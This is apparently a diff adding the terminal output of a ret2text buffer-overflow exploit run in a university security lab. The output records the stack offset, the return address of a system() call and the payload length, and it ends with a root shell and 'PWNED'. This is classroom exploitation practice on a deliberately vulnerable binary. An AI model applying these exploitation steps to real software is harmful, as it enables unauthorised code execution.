@@ -1,0 +1,20 @@
+$ python3 src/exp/ret2text_exp.py
+[*] target      = /mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2text
+[*] offset      = 0x70 (112)
+[*] ret2text    = 0x804863a  (secure: mov [esp],0x8048763; call system@plt)
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2text'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2text': pid 5382
+[*] payload len = 116
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 88B
+[x] Receiving all data: 127B
+[x] Receiving all data: 190B
+[+] Receiving all data: Done (190B)
+[*] Stopped process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2text' (pid 5382)
+There is something amazing here, do you know anything?
+Maybe I will tell you next time !uid=0(root) gid=0(root) groups=0(root)
+PWNED
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin
+[+] ret2text 拿到 shell：True
+[exit code: 0]
